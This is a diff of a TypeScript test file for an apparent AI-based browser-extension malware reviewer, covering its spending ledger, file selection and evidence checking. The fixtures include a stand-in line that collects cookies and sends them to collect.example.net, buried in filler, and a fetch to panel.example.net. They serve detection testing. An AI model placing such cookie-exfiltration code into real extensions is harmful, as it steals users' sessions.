@@ -19,7 +19,7 @@ vi.mock("cloudflare:workers", () => ({
     ) {}
   },
 }));
-const { Ledger } = await import("../worker/objects");
+const { Ledger, Review, plainVersion } = await import("../worker/objects");
 
 const ID = "ddkjiahejlhfcafbddmgiahcphecmpfh";
 const day = () => new Date().toISOString().slice(0, 10);
@@ -35,7 +35,7 @@ function ledger() {
     const rows = /^\s*SELECT/i.test(q) ? s.all(...v) : (s.run(...v), []);
     return { toArray: () => rows };
   };
-  return new Ledger({ storage: { sql: { exec } } } as never, {} as never);
+  return Object.assign(new Ledger({ storage: { sql: { exec } } } as never, {} as never), { db });
 }
 
 describe("budget", () => {
@@ -55,13 +55,35 @@ describe("budget", () => {
     expect(l.spent()).toBe(0);
   });
 
-  test("starts again the next day", () => {
-    vi.useFakeTimers({ now: new Date("2026-12-22T23:00:00Z") });
+  test("starts again the next day, prunes old spend rows, and handles explicit day reservations", () => {
+    vi.useFakeTimers({ now: new Date("2026-12-22T23:59:59Z") });
     const l = ledger();
-    expect(l.reserve(5, 5)).toBe(true);
-    expect(l.reserve(0.1, 5)).toBe(false);
-    vi.setSystemTime(new Date("2026-12-23T00:01:00Z"));
+    expect(l.reserve(5, 5, "2026-12-22")).toBe(true);
+    expect(l.reserve(0.1, 5, "2026-12-22")).toBe(false);
+    vi.setSystemTime(new Date("2026-12-23T00:00:05Z"));
+    expect(l.reserve(0.1, 5, "2026-12-23")).toBe(true);
+    // Yesterday's row stays available briefly so an in-flight review started just before midnight can settle cleanly.
+    l.settle("2026-12-22", 5, 1.25);
+    expect(l.spent("2026-12-22")).toBeCloseTo(1.25);
+    vi.setSystemTime(new Date("2026-12-26T00:01:00Z"));
     expect(l.reserve(0.1, 5)).toBe(true);
+    expect(l.db.prepare("SELECT day FROM spend ORDER BY day").all()).toEqual([{ day: "2026-12-26" }]);
+  });
+
+  test("Review normalises trailing .0 versions when deciding whether to start a new run", async () => {
+    const kept = new Map<string, unknown>([["state", { status: "done", review: { version: "1.2" }, edition: 1 }]]);
+    const setAlarm = vi.fn(async () => undefined);
+    const storage = {
+      get: async (k: string) => kept.get(k),
+      put: async (k: string, v: unknown) => void kept.set(k, v),
+      setAlarm,
+    };
+    const r = new Review({ storage, exports: {} } as never, {} as never);
+    expect(plainVersion("1.2.0.0")).toBe("1.2");
+    expect((await r.begin({ id: ID, limit: 5 }, "1.2.0.0")).status).toBe("done");
+    expect(setAlarm).not.toHaveBeenCalled();
+    expect((await r.begin({ id: ID, limit: 5 }, "1.20")).status).toBe("running");
+    expect(setAlarm).toHaveBeenCalledTimes(1);
   });
 
   test("the most a review can cost covers the biggest prompt at the dearest price", () => {
@@ -121,6 +143,41 @@ describe("choosing code", () => {
     expect(s).toMatchObject({ name: "Tool", version: "1.2", scripts: 4, filesRead: 3 });
   });
 
+  test("includes side panel, devtools and newtab pages and survives corrupt files", async () => {
+    const encoder = new TextEncoder();
+    const contents: Record<string, string> = {
+      "manifest.json": JSON.stringify(
+        manifest({
+          name: "__MSG_appName__",
+          default_locale: "en-US",
+          side_panel: { default_path: "./panel.html" },
+          devtools_page: "devtools.html",
+          chrome_url_overrides: { newtab: "newtab.html" },
+          icons: { "128": "bad.png" },
+        }),
+      ),
+      "_locales/en_US/messages.json": "{not valid json",
+      "panel.html": '<script src="panel.dat"></script><script>fetch("https://panel.example.net")</script>',
+      "panel.dat": "panelPayload()",
+      "devtools.html": "corrupt",
+      "newtab.html": "<script>newtabPayload()</script>",
+      "bad.png": "corrupt",
+      "bg.js": "corrupt",
+      "good.js": "goodCode()",
+    };
+    const s = await selectCode({
+      bytes: 1024,
+      files: Object.entries(contents).map(([path, text]) => ({ path, size: text.length })),
+      read: async (path) => {
+        if (path === "devtools.html" || path === "bad.png" || path === "bg.js") throw new Error("corrupt entry");
+        return encoder.encode(contents[path]!) as Uint8Array<ArrayBuffer>;
+      },
+    });
+    expect(s.name).toBe("__MSG_appName__");
+    expect(s.excerpts.map((e) => e.path)).toEqual(expect.arrayContaining(["panel.html", "panel.dat", "newtab.html", "good.js"]));
+    expect(s.filesRead).toBe(2);
+  });
+
   test("finds one suspicious line deep inside a huge file, whatever surrounds it", async () => {
     const filler = "function pad(){return 1};".repeat(60_000);
     const s = await select({ "manifest.json": manifest(), "bg.js": `${filler}chrome.cookies.getAll({},c=>fetch("https://collect.example.net",{body:c}));${filler}` });
@@ -140,8 +197,11 @@ const selection = (text: string): Selection => ({ name: "Tool", version: "1", ex
 const answer = (over: object = {}) => ({ verdict: "malicious" as const, confidence: "high" as const, summary: "Steals cookies.", purpose: "A tool.", manipulation: false, concerns: [{ title: "Takes cookies", severity: "high" as const, path: "bg.js", quote: "chrome.cookies.getAll({})", why: "It sends them away." }], ...over });
 
 describe("checking the answer", () => {
-  test("keeps concerns that quote real code, ignoring spacing", () => {
+  test("keeps concerns that quote real code, ignoring spacing and leading ./ or / on paths", () => {
     expect(checkAnswer(answer(), selection("await chrome.cookies\n  .getAll({})")).concerns).toHaveLength(1);
+    const prefixed = checkAnswer(answer({ concerns: [{ ...answer().concerns[0]!, path: "./bg.js" }] }), selection("chrome.cookies.getAll({})"));
+    expect(prefixed.verdict).toBe("malicious");
+    expect(prefixed.concerns[0]?.path).toBe("bg.js");
   });
   test("an accusation without real evidence is withdrawn", () => {
     const r = checkAnswer(answer(), selection("console.log('hello')"));
